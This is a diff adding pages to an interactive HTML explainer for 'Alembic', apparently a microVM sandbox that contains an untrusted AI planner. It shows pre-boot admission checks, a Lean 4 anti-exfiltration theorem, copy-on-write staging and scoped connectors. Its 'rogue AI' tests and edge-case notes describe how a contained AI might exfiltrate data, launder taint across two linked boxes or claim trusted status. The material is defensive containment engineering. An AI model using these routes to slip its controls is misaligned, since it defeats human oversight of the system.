+                    <div class="text-[var(--muted-foreground)] font-mono mode-tech">sensitivity: <span id="tag-steam">Public</span> · untrusted external web</div>
+                  </div>
+                  <button id="toggle-steam" onclick="toggleLabel('steam')" class="font-semibold px-3 py-1 rounded-sm border transition-colors"></button>
+                </div>
+              </div>
+              <div class="lg:col-span-5 space-y-2.5 text-xs">
+                <div class="rounded border p-3 tint-success"><strong class="text-[var(--success)]">Allowed:</strong> Caller requests volume by name (e.g., <code>Photos</code>).</div>
+                <div class="rounded border p-3 tint-error"><strong class="text-[var(--error)]">Rejected:</strong> Caller attempts to relabel a volume or disable admission checks.</div>
+                <pre class="mode-tech p-2.5 rounded bg-[var(--content)] border border-[var(--border)] overflow-x-auto">// Caller sends WorkspaceReq only:
+{ "id": "dedupe-photos",
+  "mounts": [{ "volume_id": "Photos" }],
+  "egress": { "kind": "none" } }
+// Layer 1 binds HostPolicy label: Sensitive</pre>
+                <button onclick="tryAiDowngrade()" class="w-full py-2 px-3 rounded border border-[var(--border)] bg-[var(--content)] hover:border-[var(--primary)] font-semibold">
+                  Test caller downgrade request
+                </button>
+                <div id="ai-downgrade-result" class="hidden rounded border p-3 tint-error space-y-1">
+                  <div class="font-semibold text-[var(--error)]">Rejected</div>
+                  <p class="mode-plain"><code>Bank Account</code> remains <code>Sensitive</code>. Only the operator socket can mutate labels.</p>
+                  <p class="mode-tech">Rejected by strict <code>deny_unknown_fields</code> JSON + Operator-only <code>SetVolumeLabels</code> over <code>SO_PEERCRED</code> socket.</p>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Sub-tour 2: Unsafe Plan vs Safe Split -->
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div>
+              <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Section 2 of 5</div>
+              <h2 class="text-lg font-bold">Pre-boot admission check and task decomposition</h2>
+            </div>
+            <div class="flex flex-col sm:flex-row gap-2 text-xs">
+              <button id="plan-unsafe" onclick="setPlan('unsafe')" class="flex-1 py-2.5 px-4 rounded font-semibold border transition-colors">Combined plan (denied)</button>
+              <button id="plan-safe" onclick="setPlan('safe')" class="flex-1 py-2.5 px-4 rounded font-semibold border transition-colors">Decomposed plan (3 microVMs)</button>
+            </div>
+            <div id="view-plan-unsafe" class="rounded-md p-4 border tint-error pulse-block space-y-3">
+              <div class="flex flex-wrap items-center justify-between gap-2">
+                <div>
+                  <div class="text-xs font-bold uppercase tracking-wider text-[var(--error)]">Denied before boot</div>
+                  <div class="text-sm font-semibold">Single workspace combines sensitive volumes and unrestricted egress</div>
+                </div>
+                <span class="text-xs font-semibold px-3 py-1 rounded-sm bg-[var(--card)] border border-[var(--border)]">0 VMs started</span>
+              </div>
+              <div class="flex flex-wrap items-center gap-2 text-xs">
+                <span class="px-3 py-1.5 rounded border tint-error font-medium">Bank Account (Private)</span>
+                <span class="font-bold text-[var(--muted-foreground)]">+</span>
+                <span class="px-3 py-1.5 rounded border tint-error font-medium">Photos (Private)</span>
+                <span class="font-bold text-[var(--muted-foreground)]">+</span>
+                <span class="px-3 py-1.5 rounded border tint-warning font-medium">Open Internet</span>
+                <span class="font-bold text-[var(--muted-foreground)]">&rarr;</span>
+                <span class="px-3 py-1.5 rounded border tint-error font-bold text-[var(--error)]">DENY</span>
+              </div>
+              <p class="text-xs text-[var(--muted-foreground)] mode-plain">Workspaces with unrestricted outbound access may not mount sensitive data when untrusted input is present. Admission fails before branching or VM creation.</p>
+              <p class="text-xs text-[var(--muted-foreground)] mode-tech">Violates Invariant #2 (Anti-Exfiltration): <code>untrusted &amp;&amp; sensitive &amp;&amp; unrestricted &amp;&amp; !override</code>.</p>
+            </div>
+            <div id="view-plan-safe" class="hidden space-y-3">
+              <div class="rounded border p-3 tint-success text-xs"><strong class="text-[var(--success)]">Admitted:</strong> Split into 3 isolated microVMs with no shared state or implicit network path.</div>
+              <div class="grid grid-cols-1 md:grid-cols-3 gap-3 text-xs">
+                <div class="bg-[var(--content)] border border-[var(--border)] rounded-md p-4 space-y-2">
+                  <div class="flex justify-between"><span class="font-semibold uppercase" style="color:var(--chart-1)">VM 1</span><span class="px-2 py-0.5 rounded-sm border border-[var(--border)]">No Web</span></div>
+                  <div class="text-sm font-bold">Bank Check</div>
+                  <p class="text-[var(--muted-foreground)]">Read-only statements from a tiny connector. Completely unplugged from the internet.</p>
+                  <div class="p-2 rounded bg-[var(--card)] border border-[var(--border)] text-[var(--success)]">&ldquo;3 charges totaling $114.20.&rdquo;</div>
+                </div>
+                <div class="bg-[var(--content)] border border-[var(--border)] rounded-md p-4 space-y-2">
+                  <div class="flex justify-between"><span class="font-semibold uppercase" style="color:var(--chart-2)">VM 2</span><span class="px-2 py-0.5 rounded-sm border border-[var(--border)]">100% Offline</span></div>
+                  <div class="text-sm font-bold">Photo Cleanup</div>
+                  <p class="text-[var(--muted-foreground)]">Works on a temporary copy of Photos. Real originals stay locked outside.</p>
+                  <div class="p-2 rounded bg-[var(--card)] border border-[var(--border)] text-[var(--success)]">&ldquo;3 duplicates ready to preview.&rdquo;</div>
+                </div>
+                <div class="bg-[var(--content)] border border-[var(--border)] rounded-md p-4 space-y-2">
+                  <div class="flex justify-between"><span class="font-semibold uppercase" style="color:var(--chart-3)">VM 3</span><span class="px-2 py-0.5 rounded-sm border border-[var(--border)]">Web Only</span></div>
+                  <div class="text-sm font-bold">Steam Deals</div>
+                  <p class="text-[var(--muted-foreground)]">Open web allowed, zero private data inside. Even if tricked, nothing to steal.</p>
+                  <div class="p-2 rounded bg-[var(--card)] border border-[var(--border)] text-[var(--success)]">&ldquo;Hades II 30% off, Stardew 50% off.&rdquo;</div>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Sub-tour 3: 24-Case Math Loophole Tester -->
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div>
+                <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Section 3 of 5</div>
+                <h2 class="text-lg font-bold">Exhaustive verification (24-case reduced model)</h2>
+                <p class="text-xs text-[var(--muted-foreground)] mt-0.5">Toggle inputs or step through all 24 states (2 &times; 2 &times; 3 &times; 2). The full model generalizes this across arbitrary pipe graphs.</p>
+              </div>
+              <button onclick="runProofSweep()" class="px-3 py-1.5 rounded text-xs font-semibold bg-[var(--primary)] text-[var(--primary-foreground)]">Sweep all 24 states</button>
+            </div>
+            <div class="grid grid-cols-1 lg:grid-cols-12 gap-4 items-start">
+              <div class="lg:col-span-7 space-y-3">
+                <div class="grid grid-cols-2 gap-2 text-xs">
+                  <button onclick="flipProofInput('untrusted')" class="text-left rounded border border-[var(--border)] bg-[var(--content)] p-2.5 flex items-center justify-between"><span class="font-semibold">Untrusted Input?</span><span id="pi-untrusted" class="font-mono font-semibold px-2 py-0.5 rounded border"></span></button>
+                  <button onclick="flipProofInput('sensitive')" class="text-left rounded border border-[var(--border)] bg-[var(--content)] p-2.5 flex items-center justify-between"><span class="font-semibold">Private Data?</span><span id="pi-sensitive" class="font-mono font-semibold px-2 py-0.5 rounded border"></span></button>
+                  <button onclick="flipProofInput('egress')" class="text-left rounded border border-[var(--border)] bg-[var(--content)] p-2.5 flex items-center justify-between"><span class="font-semibold">Internet Access</span><span id="pi-egress" class="font-mono font-semibold px-2 py-0.5 rounded border"></span></button>
+                  <button onclick="flipProofInput('override')" class="text-left rounded border border-[var(--border)] bg-[var(--content)] p-2.5 flex items-center justify-between"><span class="font-semibold">Manual Override?</span><span id="pi-override" class="font-mono font-semibold px-2 py-0.5 rounded border"></span></button>
+                </div>
+                <div id="proof-verdict" class="rounded border p-3 text-xs"></div>
+                <div class="flex items-center justify-between text-xs"><span class="font-semibold">All 24 states</span><span id="sweep-status" class="font-mono text-[var(--muted-foreground)]">Click any cell or sweep</span></div>
+                <div id="truth-grid" class="grid grid-cols-6 sm:grid-cols-8 gap-1.5"></div>
+              </div>
+              <div class="lg:col-span-5 space-y-2.5 text-xs">
+                <div class="rounded bg-[var(--content)] border border-[var(--border)] p-3 space-y-1.5">
+                  <div class="font-semibold">Decoded <button class="jargon-term" onclick="openJargon('lean4')">Lean 4</button> theorem</div>
+                  <pre class="p-2.5 rounded bg-[var(--background)] border border-[var(--border)] overflow-x-auto leading-relaxed">theorem admit_forbids_exfiltration (ws) :
+  admitWorkspace ws = true <strong style="color:var(--primary)">→</strong>
+    <strong style="color:var(--error)">¬</strong> (ws.untrusted <strong style="color:var(--chart-2)">∧</strong> ws.sensitive <strong style="color:var(--chart-2)">∧</strong>
+       ws.egress = .unrestricted <strong style="color:var(--chart-2)">∧</strong>
+       ws.override = false) := <strong style="color:var(--success)">by</strong>
+  cases ... &lt;;&gt; <strong style="color:var(--success)">decide</strong></pre>
+                  <div class="flex flex-wrap gap-1.5">
+                    <button onclick="explainSymbol('arrow')" class="px-2 py-1 rounded border border-[var(--border)] bg-[var(--card)] font-mono">&rarr;</button>
+                    <button onclick="explainSymbol('not')" class="px-2 py-1 rounded border border-[var(--border)] bg-[var(--card)] font-mono">&not;</button>
+                    <button onclick="explainSymbol('and')" class="px-2 py-1 rounded border border-[var(--border)] bg-[var(--card)] font-mono">&and;</button>
+                    <button onclick="explainSymbol('decide')" class="px-2 py-1 rounded border border-[var(--border)] bg-[var(--card)] font-mono">by decide</button>
+                  </div>
+                  <div id="symbol-box" class="p-2.5 rounded bg-[var(--background)] border border-[var(--border)] text-[var(--muted-foreground)] leading-relaxed"></div>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Sub-tour 4: Outside-In Photo Demo -->
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div>
+              <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Section 4 of 5</div>
+              <h2 class="text-lg font-bold">Copy-on-write staging and host-side diff</h2>
+              <p class="text-xs text-[var(--muted-foreground)] mt-0.5">Writes land on a CoW branch inside the VM. After teardown, the host diffs base snapshot vs. branch before committing or discarding.</p>
+            </div>
+            <div class="flex flex-wrap items-center gap-2 text-xs">
+              <button id="btn-run-photo" onclick="runPhotoDemo()" class="px-3.5 py-2 rounded font-semibold bg-[var(--primary)] text-[var(--primary-foreground)]">Run Photo Cleanup</button>
+              <button id="btn-preview" onclick="showPhotoPreview()" disabled class="px-3.5 py-2 rounded border border-[var(--border)] bg-[var(--content)] font-semibold disabled:opacity-40">Preview Changes</button>
+              <button id="btn-keep" onclick="decidePhotos('keep')" disabled class="px-3.5 py-2 rounded border font-semibold disabled:opacity-40 tint-success text-[var(--success)]">Keep</button>
+              <button id="btn-undo" onclick="decidePhotos('undo')" disabled class="px-3.5 py-2 rounded border font-semibold disabled:opacity-40 tint-error text-[var(--error)]">Undo Everything</button>
+              <button onclick="resetPhotoDemo()" class="ml-auto px-3 py-2 rounded border border-[var(--border)] bg-[var(--content)] text-[var(--muted-foreground)]">Reset</button>
+            </div>
+            <div id="photo-status" class="rounded border p-3 text-xs"></div>
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="rounded-md bg-[var(--content)] border border-[var(--border)] p-3.5 space-y-2.5">
+                <div class="flex items-center justify-between gap-2"><div><div class="font-bold">Your Real Photos Folder</div><div id="real-subtitle" class="text-[var(--muted-foreground)]"></div></div><span id="real-badge" class="px-2 py-0.5 rounded-sm border border-[var(--border)] bg-[var(--card)]"></span></div>
+                <div id="real-photos-grid" class="grid grid-cols-2 sm:grid-cols-3 gap-2"></div>
+              </div>
+              <div class="rounded-md bg-[var(--content)] border border-[var(--border)] p-3.5 space-y-2.5">
+                <div class="flex items-center justify-between gap-2"><div><div id="temp-title" class="font-bold"></div><div id="temp-subtitle" class="text-[var(--muted-foreground)]"></div></div><span id="temp-badge" class="px-2 py-0.5 rounded-sm border border-[var(--border)] bg-[var(--card)]"></span></div>
+                <div id="temp-photos-grid" class="grid grid-cols-2 sm:grid-cols-3 gap-2"></div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Sub-tour 5: Connectors, Rogue AI & Clean Forever -->
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div>
+              <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Section 5 of 5</div>
+              <h2 class="text-lg font-bold">Scoped connectors, storage separation, and A/B rollback</h2>
+            </div>
+            <div class="grid grid-cols-1 md:grid-cols-11 gap-2 items-stretch text-xs">
+              <div id="chain-bank" class="md:col-span-3 rounded-md border border-[var(--border)] bg-[var(--content)] p-3 space-y-1 transition-all"><div class="font-bold">Your Bank</div><p class="text-[var(--muted-foreground)]">Only talks to the tiny connector&mdash;never to the AI room.</p></div>
+              <div class="md:col-span-1 flex items-center justify-center font-bold text-[var(--primary)]">&rlarr;</div>
+              <div id="chain-connector" class="md:col-span-3 rounded-md border border-[var(--border)] bg-[var(--content)] p-3 space-y-1 transition-all"><div class="font-bold">Tiny Bank Connector</div><p class="text-[var(--muted-foreground)]">Read-only key, zero AI inside, no &ldquo;transfer money&rdquo; button.</p></div>
+              <div class="md:col-span-1 flex items-center justify-center font-bold text-[var(--success)]">&rarr;</div>
+              <div id="chain-ai" class="md:col-span-3 rounded-md border border-[var(--border)] bg-[var(--content)] p-3 space-y-1 transition-all"><div class="font-bold">Disposable AI Room</div><p class="text-[var(--muted-foreground)]">Zero password, zero internet, evaporates on exit.</p></div>
+            </div>
+            <div class="grid grid-cols-1 sm:grid-cols-3 gap-2 text-xs">
+              <button id="rogue-btn-steal" onclick="runRogueTest('steal')" class="text-left rounded border border-[var(--border)] bg-[var(--content)] p-3"><div class="font-semibold">Attempt credential read / write op</div><div class="text-[var(--muted-foreground)] mt-0.5">Rogue AI grabs password or starts transfer</div></button>
+              <button id="rogue-btn-phone" onclick="runRogueTest('phone')" class="text-left rounded border border-[var(--border)] bg-[var(--content)] p-3"><div class="font-semibold">Attempt outbound connection</div><div class="text-[var(--muted-foreground)] mt-0.5">Rogue AI mails transactions out</div></button>
+              <button id="rogue-btn-honest" onclick="runRogueTest('honest')" class="text-left rounded border border-[var(--border)] bg-[var(--content)] p-3"><div class="font-semibold">Residual risks / guardrails</div><div class="text-[var(--muted-foreground)] mt-0.5">Cloud AI pipe, no link leaks, raw numbers</div></button>
+            </div>
+            <div id="rogue-result" class="rounded border p-3 text-xs"></div>
+
+            <!-- Clean Forever: 3 Buckets + Update Rewind -->
+            <div class="pt-3 border-t border-[var(--border)] space-y-3">
+              <h3 class="text-sm font-bold">Storage separation and A/B rollback</h3>
+              <div class="grid grid-cols-1 md:grid-cols-3 gap-3 text-xs">
+                <div class="rounded bg-[var(--content)] border border-[var(--border)] p-3" style="border-top:3px solid var(--chart-1)"><div class="font-bold">1. OS and app images</div><p class="text-[var(--muted-foreground)] mt-1">Read-only mounts. Runtime workloads cannot modify binaries or install persistence hooks.</p></div>
+                <div class="rounded bg-[var(--content)] border border-[var(--border)] p-3" style="border-top:3px solid var(--success)"><div class="font-bold">2. Persistent state volumes</div><p class="text-[var(--muted-foreground)] mt-1">Scoped per app or domain. Removing an app removes only its volume.</p></div>
+                <div class="rounded bg-[var(--content)] border border-[var(--border)] p-3" style="border-top:3px solid var(--chart-3)"><div class="font-bold">3. Ephemeral task branches</div><p class="text-[var(--muted-foreground)] mt-1">Discarded on exit unless committed via explicit Keep.</p></div>
+              </div>
+              <div class="flex flex-wrap items-center gap-2 text-xs">
+                <button onclick="setUpdateState('broken')" class="px-3 py-1.5 rounded border font-semibold tint-error text-[var(--error)]">Simulate failed update</button>
+                <button id="btn-rewind-v42" onclick="setUpdateState('rewound')" disabled class="px-3 py-1.5 rounded border font-semibold disabled:opacity-40 tint-success text-[var(--success)]">Roll back to Version 42</button>
+                <button onclick="setUpdateState('ready')" class="px-2.5 py-1.5 rounded border border-[var(--border)] bg-[var(--content)] text-[var(--muted-foreground)]">Reset</button>
+              </div>
+              <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+                <div id="ver-42-card" class="rounded border p-3 space-y-1"><div class="flex justify-between font-bold"><span>Version 42 (Working)</span><span id="ver-42-badge" class="px-2 py-0.5 rounded-sm border"></span></div><p id="ver-42-desc" class="text-[var(--muted-foreground)]"></p></div>
+                <div id="ver-43-card" class="rounded border p-3 space-y-1"><div class="flex justify-between font-bold"><span>Version 43 (Side-by-Side)</span><span id="ver-43-badge" class="px-2 py-0.5 rounded-sm border"></span></div><p id="ver-43-desc" class="text-[var(--muted-foreground)]"></p></div>
+              </div>
+              <div id="update-status-banner" class="rounded border p-3 text-xs"></div>
+            </div>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 3: HOLISTIC SYSTEM MAP ==================== -->
+        <section id="page-3" class="page-panel space-y-4">
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div>
+                <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Architecture</div>
+                <h2 class="text-lg font-bold">System map</h2>
+                <p class="text-xs text-[var(--muted-foreground)]">Select any component to inspect its role and current status.</p>
+              </div>
+              <div class="flex flex-wrap gap-2 text-xs">
+                <span class="px-2 py-0.5 rounded bg-[var(--content)] border border-[var(--border)] text-[var(--success)]">&bull; Implemented</span>
+                <span class="px-2 py-0.5 rounded bg-[var(--content)] border border-[var(--border)] text-[var(--warning)]">&bull; Prototype</span>
+                <span class="px-2 py-0.5 rounded bg-[var(--content)] border border-[var(--border)] text-[var(--primary)]">&bull; Reused</span>
+              </div>
+            </div>
+            <div class="w-full overflow-x-auto rounded bg-[var(--content)] border border-[var(--border)] p-3">
+              <svg id="holistic-svg" viewBox="0 0 920 510" class="w-full min-w-[720px] h-auto" role="img" aria-label="Interactive Alembic Holistic Architecture Map">
+                <defs>
+                  <marker id="arrow" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                    <path d="M 0 1 L 10 5 L 0 9 z" fill="var(--muted-foreground)" />
+                  </marker>
+                </defs>
+                <rect x="10" y="10" width="900" height="94" rx="4" fill="var(--card)" stroke="var(--border)" stroke-dasharray="4 3" />
+                <text x="24" y="30" font-size="12" font-weight="700" fill="var(--muted-foreground)">LAYER 3 &amp; UPSTREAM — Workstation CLI, Untrusted AI Planner &amp; Upstream App Acquisition</text>
+                <rect x="10" y="116" width="900" height="142" rx="4" fill="var(--card)" stroke="var(--primary)" stroke-opacity="0.5" />
+                <text x="24" y="136" font-size="12" font-weight="700" fill="var(--primary)">LAYER 1 — Policy, State &amp; Supervisor</text>
+                <rect x="10" y="270" width="900" height="140" rx="4" fill="var(--card)" stroke="var(--border)" />
+                <text x="24" y="290" font-size="12" font-weight="700" fill="var(--muted-foreground)">LAYER 2 — MicroVM Workloads &amp; Proxies</text>
+                <rect x="10" y="422" width="900" height="78" rx="4" fill="var(--card)" stroke="var(--border)" />
+                <text x="24" y="442" font-size="12" font-weight="700" fill="var(--muted-foreground)">LAYER 0 — Linux + KVM + Btrfs &amp; Verification Harnesses</text>
+                <line x1="150" y1="90" x2="150" y2="148" stroke="var(--muted-foreground)" stroke-width="1.5" marker-end="url(#arrow)" />
+                <line x1="450" y1="90" x2="450" y2="148" stroke="var(--muted-foreground)" stroke-width="1.5" marker-end="url(#arrow)" />
+                <line x1="760" y1="90" x2="760" y2="300" stroke="var(--muted-foreground)" stroke-width="1.5" stroke-dasharray="4 2" marker-end="url(#arrow)" />
+                <line x1="295" y1="196" x2="335" y2="196" stroke="var(--muted-foreground)" stroke-width="1.5" marker-end="url(#arrow)" />
+                <line x1="150" y1="244" x2="150" y2="300" stroke="var(--muted-foreground)" stroke-width="1.5" marker-end="url(#arrow)" />
+                <line x1="450" y1="244" x2="450" y2="300" stroke="var(--muted-foreground)" stroke-width="1.5" marker-end="url(#arrow)" />
+                <line x1="650" y1="244" x2="650" y2="300" stroke="var(--muted-foreground)" stroke-width="1.5" marker-end="url(#arrow)" />
+                <line x1="450" y1="396" x2="450" y2="450" stroke="var(--muted-foreground)" stroke-width="1.5" marker-end="url(#arrow)" />
+                <g class="svg-node" data-node="ai-ux" onclick="selectMapNode('ai-ux')"><rect x="26" y="42" width="250" height="48" rx="3" fill="var(--content)" stroke="var(--warning)" stroke-width="1.5" /><text x="38" y="62" font-size="12" font-weight="700" fill="var(--foreground)">alembicctl &amp; AI Planner</text><text x="38" y="79" font-size="12" fill="var(--warning)">CLI Built · Planner Forced Untrusted</text></g>
+                <g class="svg-node" data-node="control-api" onclick="selectMapNode('control-api')"><rect x="315" y="42" width="270" height="48" rx="3" fill="var(--content)" stroke="var(--success)" stroke-width="1.5" /><text x="327" y="62" font-size="12" font-weight="700" fill="var(--foreground)">Tiered Control API</text><text x="327" y="79" font-size="12" fill="var(--success)">Operator + Planner · HostPolicy Split</text></g>
+                <g class="svg-node" data-node="fetcher" onclick="selectMapNode('fetcher')"><rect x="625" y="42" width="268" height="48" rx="3" fill="var(--content)" stroke="var(--warning)" stroke-width="1.5" /><text x="637" y="62" font-size="12" font-weight="700" fill="var(--foreground)">OCI Fetcher Box (Prototype)</text><text x="637" y="79" font-size="12" fill="var(--warning)">KVM-Verified · TLS/Crates Deferred</text></g>
+                <g class="svg-node" data-node="gatekeeper" onclick="selectMapNode('gatekeeper')"><rect x="26" y="150" width="268" height="94" rx="3" fill="var(--content)" stroke="var(--success)" stroke-width="1.5" /><text x="38" y="171" font-size="12" font-weight="700" fill="var(--foreground)">Gatekeeper + HostPolicyStore</text><text x="38" y="190" font-size="12" fill="var(--success)">Lean 4 Model + Diff Tests</text><text x="38" y="208" font-size="12" fill="var(--muted-foreground)">Unified validate_id · Ed25519 Overrides</text><text x="38" y="226" font-size="12" fill="var(--muted-foreground)">Propagated workspace_untrusted taint</text></g>
+                <g class="svg-node" data-node="pid1-ab" onclick="selectMapNode('pid1-ab')"><rect x="336" y="150" width="228" height="94" rx="3" fill="var(--content)" stroke="var(--success)" stroke-width="1.5" /><text x="348" y="171" font-size="12" font-weight="700" fill="var(--foreground)">Rust PID 1 &amp; Signed A/B</text><text x="348" y="190" font-size="12" fill="var(--success)">QEMU Tested · AbBoot.lean</text><text x="348" y="208" font-size="12" fill="var(--muted-foreground)">Ed25519 Slots · Pinned min_sv Floor</text><text x="348" y="226" font-size="12" fill="var(--muted-foreground)">init.scope + boxes/ Cgroup Active</text></g>
+                <g class="svg-node" data-node="state-sec" onclick="selectMapNode('state-sec')"><rect x="586" y="150" width="307" height="94" rx="3" fill="var(--content)" stroke="var(--success)" stroke-width="1.5" /><text x="598" y="171" font-size="12" font-weight="700" fill="var(--foreground)">CoW StateMgr &amp; Secret Broker</text><text x="598" y="190" font-size="12" fill="var(--success)">StateMachine.lean + squota</text><text x="598" y="208" font-size="12" fill="var(--muted-foreground)">Chained-Symlink + Live-Attach Lock</text><text x="598" y="226" font-size="12" fill="var(--muted-foreground)">ChaCha20 RAM Mount + 0-Byte Lock Fix</text></g>
+                <g class="svg-node" data-node="ephemeral-vm" onclick="selectMapNode('ephemeral-vm')"><rect x="26" y="302" width="275" height="94" rx="3" fill="var(--content)" stroke="var(--success)" stroke-width="1.5" /><text x="38" y="323" font-size="12" font-weight="700" fill="var(--foreground)">Ephemeral AI / Task MicroVM</text><text x="38" y="342" font-size="12" fill="var(--success)">Zero NIC · UID 65534 · 0 Caps</text><text x="38" y="360" font-size="12" fill="var(--muted-foreground)">virtiofsd UID Squash + SOCK_CLOEXEC</text><text x="38" y="378" font-size="12" fill="var(--muted-foreground)">Evaporates -&gt; Outside-In Diff</text></g>
+                <g class="svg-node" data-node="perm-svc" onclick="selectMapNode('perm-svc')"><rect x="320" y="302" width="265" height="94" rx="3" fill="var(--content)" stroke="var(--success)" stroke-width="1.5" /><text x="332" y="323" font-size="12" font-weight="700" fill="var(--foreground)">Permanent App / Connector Boxes</text><text x="332" y="342" font-size="12" fill="var(--success)">SQLite Exclusive · Notes Svc</text><text x="332" y="360" font-size="12" fill="var(--muted-foreground)">Explicit AF_VSOCK pipes only</text><text x="332" y="378" font-size="12" fill="var(--muted-foreground)">Read-only keys never enter AI rooms</text></g>
+                <g class="svg-node" data-node="proxies" onclick="selectMapNode('proxies')"><rect x="604" y="302" width="289" height="94" rx="3" fill="var(--content)" stroke="var(--warning)" stroke-width="1.5" /><text x="616" y="323" font-size="12" font-weight="700" fill="var(--foreground)">L7 Egress &amp; Ingress Proxies</text><text x="616" y="342" font-size="12" fill="var(--success)">DNS · SSRF · Redirect · CL.0</text><text x="616" y="360" font-size="12" fill="var(--muted-foreground)">AF_VSOCK CID=2 &lt;-&gt; Allowlisted Hosts</text><text x="616" y="378" font-size="12" fill="var(--warning)">Planned: hyper + rustls TLS</text></g>
+                <g class="svg-node" data-node="layer0" onclick="selectMapNode('layer0')"><rect x="26" y="452" width="540" height="36" rx="2" fill="var(--content)" stroke="var(--primary)" stroke-width="1.5" /><text x="38" y="474" font-size="12" font-weight="600" fill="var(--foreground)">Layer 0: Stock Linux 6.18 (makeModulesClosure) + KVM + virtiofsd + Btrfs squota</text></g>
+                <g class="svg-node" data-node="verify" onclick="selectMapNode('verify')"><rect x="582" y="452" width="311" height="36" rx="2" fill="var(--content)" stroke="var(--success)" stroke-width="1.5" /><text x="594" y="474" font-size="12" font-weight="600" fill="var(--success)">Verification &amp; Test Harnesses</text></g>
+              </svg>
+            </div>
+            <div id="map-node-detail" class="p-4 rounded bg-[var(--content)] border border-[var(--border)] text-sm space-y-2"></div>
+          </div>
+
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <h3 class="text-base font-bold">The Six Core Primitives (Click any primitive)</h3>
+            <div class="grid grid-cols-2 sm:grid-cols-3 gap-2.5" id="primitives-grid"></div>
+            <div id="primitive-detail" class="p-4 rounded bg-[var(--content)] border border-[var(--border)] text-sm space-y-2"></div>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 4: GATEKEEPER & FORMAL PROOFS ==================== -->
+        <section id="page-4" class="page-panel space-y-4">
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <h2 class="text-lg font-bold">Gatekeeper &amp; Formal Proofs (Stopping Leaks Before Boot)</h2>
+            <p class="text-sm text-[var(--muted-foreground)] mode-plain">Before Alembic touches disk or boots a <button class="jargon-term" onclick="openJargon('microvm')">microVM</button>, the Gatekeeper blocks the <button class="jargon-term" onclick="openJargon('lethal-trifecta')">Lethal Trifecta</button> across the whole pipe graph using OS-owned <button class="jargon-term" onclick="openJargon('host-policy')">HostPolicy</button>.</p>
+            <p class="text-sm text-[var(--muted-foreground)] mode-tech"><code>crates/gatekeeper</code> mirrors <code>proofs/Gatekeeper.lean</code>: unified <code>validate_id</code>/<code>isValidId</code>, monotone <button class="jargon-term" onclick="openJargon('fixed-point')">least fixed point</button> over <code>(untrusted, sensitive, reachable)</code>, exclusive-volume locking, anti-exfiltration rules, and <button class="jargon-term" onclick="openJargon('ed25519')">Ed25519</button> <code>verify_strict</code> override checks.</p>
+            <div class="flex flex-wrap gap-2" id="gk-scenarios"></div>
+            <div id="gk-output" class="p-4 rounded bg-[var(--content)] border border-[var(--border)] space-y-3 text-sm"></div>
+            <details class="tricky-callout">
+              <summary><span>Edge cases: 2-hop taint laundering and caller-declared trust</span><span class="callout-chevron">&#9654;</span></summary>
+              <div class="callout-body space-y-2">
+                <p><strong>Trap 1 — Splitting the attack across two boxes:</strong> Putting untrusted AI in Box A (no internet) and wiring it over <button class="jargon-term" onclick="openJargon('vsock')">AF_VSOCK</button> to Box B (internet) is caught by <button class="jargon-term" onclick="openJargon('taint-closure')">transitive taint closure</button> across pipes and leases.</p>
+                <p><strong>Trap 2 — Planner self-declaring <code>Trusted</code>:</strong> <code>control-api</code> forces <code>workspace.integrity = Untrusted</code> on the Planner socket AND taints created branches from Gatekeeper's propagated <code>decision.workspace_untrusted</code>.</p>
+              </div>
+            </details>
+          </div>
+          <div class="grid grid-cols-1 md:grid-cols-3 gap-3 text-xs">
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-1.5">
+              <div class="font-bold text-[var(--primary)]">1. Formal models (<button class="jargon-term" onclick="openJargon('lean4')">Lean 4</button>)</div>
+              <p class="text-[var(--muted-foreground)]"><code>lean -DwarningAsError=true</code> checks <code>Gatekeeper.lean</code>, <code>StateMachine.lean</code>, and <code>AbBoot.lean</code> (namespace <code>Alembic</code>) with zero <button class="jargon-term" onclick="openJargon('zero-sorry')"><code>sorry</code></button>.</p>
+            </div>
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-1.5">
+              <div class="font-bold text-[var(--primary)]">2. <button class="jargon-term" onclick="openJargon('diff-fuzz')">Differential tests</button> (Rust vs. Lean)</div>
+              <p class="text-[var(--muted-foreground)]"><code>alembic-fuzz-diff</code> feeds identical concrete fixtures and randomized traces into both the Lean models and the Rust crates to detect behavioral drift.</p>
+            </div>
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-1.5">
+              <div class="font-bold text-[var(--warning)]">3. <button class="jargon-term" onclick="openJargon('proof-inversion')">Proof-Boundary Inversion</button></div>
+              <p class="text-[var(--muted-foreground)]">Critical bugs in systems like this typically live in unverified glue <em>outside</em> the formal model (HTTP parsing, lockfiles, symlink handling). Formal models do not replace adversarial testing.</p>
+            </div>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 5: MICROVMS & ZERO-CAP GUEST ==================== -->
+        <section id="page-5" class="page-panel space-y-4">
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
